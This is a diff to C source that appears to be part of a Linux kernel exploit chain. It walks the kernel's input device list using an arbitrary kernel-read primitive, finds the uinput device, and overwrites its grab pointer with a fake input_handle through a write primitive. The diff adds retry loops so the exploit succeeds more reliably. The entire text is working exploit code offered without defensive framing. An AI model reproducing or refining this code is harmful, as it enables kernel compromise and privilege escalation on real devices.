@@ -252,55 +252,69 @@ int koz_chain_selfcell(struct koz_chain *c, int first_armed) {
 int koz_chain_uinput_arm(struct koz_chain *c) {
     unsigned long long head = KOZ_LINK_INPUT_DEVLIST + c->slide;
     unsigned long long h = c->base + KOZ_UHID_DATA_OFF + KOZ_COFF_H;
-    unsigned long long node, dev = 0;
-    unsigned char buf[KOZ_IDEV_SIZE];
 
     if (c->uin_fd < 0)
         return -1;
-    if (koz_chain_read_n(c, head, buf, 16) < 0) {
-        KOZ_LOG("[!] input_dev_list head read failed");
-        return -1;
-    }
-    node = koz_ld64(buf + 8);           /* head.prev = newest device */
-    for (int hop = 0; hop < 8; hop++) {
-        if (!koz_is_kptr(node) || (node & 7) || node == head)
-            break;
-        dev = node - KOZ_IDEV_NODE;
-        if (koz_chain_read_n(c, dev, buf, KOZ_IDEV_SIZE) < 0) {
-            KOZ_LOG("[!] input_dev read failed hop=%d", hop);
-            dev = 0;
-            break;
-        }
-        if (koz_ld64(buf + KOZ_IDEV_ID) == KOZ_UIDEV_ID_QWORD) {
-            KOZ_LOG("[krn] uinput dev=%#llx hop=%d", dev, hop + 1);
-            break;
-        }
-        dev = 0;
-        node = koz_ld64(buf + KOZ_IDEV_NODE + 8);   /* node.prev */
-    }
-    if (!dev)
-        return -1;
-    /* Point ->grab at the anchor's fake input_handle.  Both halves go
-     * through the pad chain; nothing injects into the carrier between
-     * them, so the intermediate pointer is never dereferenced. */
-    for (int t = 0; t < 3; t++) {
-        unsigned long long got;
+    /* A single stale read through the carrier used to abort the whole
+     * boot's chance; the head read and the list walk are read-only, so
+     * retrying them a few times is safe. */
+    for (int attempt = 0; attempt < 3; attempt++) {
+        unsigned long long node, dev = 0;
+        unsigned char buf[KOZ_IDEV_SIZE];
+        int hop;
 
-        if (koz_chain_pad_write(c, dev + KOZ_IDEV_GRAB, EV_ABS, 0,
-                                (int)(unsigned)(h & 0xffffffff)) < 0)
-            return -1;
-        if (koz_chain_pad_write(c, dev + KOZ_IDEV_GRAB + 4, EV_ABS, 0,
-                                (int)(unsigned)(h >> 32)) < 0)
-            return -1;
-        if (koz_chain_read_n(c, dev + KOZ_IDEV_GRAB, buf, 64) < 0)
+        if (koz_chain_read_n(c, head, buf, 16) < 0) {
+            KOZ_LOG("[!] input_dev_list head read failed try=%d", attempt + 1);
+            usleep(2000);
             continue;
-        got = koz_ld64(buf);
-        KOZ_LOG("[%c] grab try %d got=%#llx want=%#llx",
-                got == h ? '+' : '-', t + 1, got, h);
-        if (got == h) {
-            c->uchain = 1;
-            return 0;
         }
+        node = koz_ld64(buf + 8);           /* head.prev = newest device */
+        for (hop = 0; hop < 16; hop++) {
+            if (!koz_is_kptr(node) || (node & 7) || node == head) {
+                KOZ_LOG("[!] input_dev walk stop hop=%d node=%#llx", hop, node);
+                break;
+            }
+            dev = node - KOZ_IDEV_NODE;
+            if (koz_chain_read_n(c, dev, buf, KOZ_IDEV_SIZE) < 0) {
+                KOZ_LOG("[!] input_dev read failed hop=%d", hop);
+                dev = 0;
+                break;
+            }
+            if (koz_ld64(buf + KOZ_IDEV_ID) == KOZ_UIDEV_ID_QWORD) {
+                KOZ_LOG("[krn] uinput dev=%#llx hop=%d try=%d", dev, hop + 1,
+                        attempt + 1);
+                break;
+            }
+            dev = 0;
+            node = koz_ld64(buf + KOZ_IDEV_NODE + 8);   /* node.prev */
+        }
+        if (!dev) {
+            usleep(2000);
+            continue;
+        }
+        /* Point ->grab at the anchor's fake input_handle.  Both halves go
+         * through the pad chain; nothing injects into the carrier between
+         * them, so the intermediate pointer is never dereferenced. */
+        for (int t = 0; t < 3; t++) {
+            unsigned long long got;
+
+            if (koz_chain_pad_write(c, dev + KOZ_IDEV_GRAB, EV_ABS, 0,
+                                    (int)(unsigned)(h & 0xffffffff)) < 0)
+                return -1;
+            if (koz_chain_pad_write(c, dev + KOZ_IDEV_GRAB + 4, EV_ABS, 0,
+                                    (int)(unsigned)(h >> 32)) < 0)
+                return -1;
+            if (koz_chain_read_n(c, dev + KOZ_IDEV_GRAB, buf, 64) < 0)
+                continue;
+            got = koz_ld64(buf);
+            KOZ_LOG("[%c] grab try %d got=%#llx want=%#llx",
+                    got == h ? '+' : '-', t + 1, got, h);
+            if (got == h) {
+                c->uchain = 1;
+                return 0;
+            }
+        }
+        return -1;
     }
     return -1;
 }
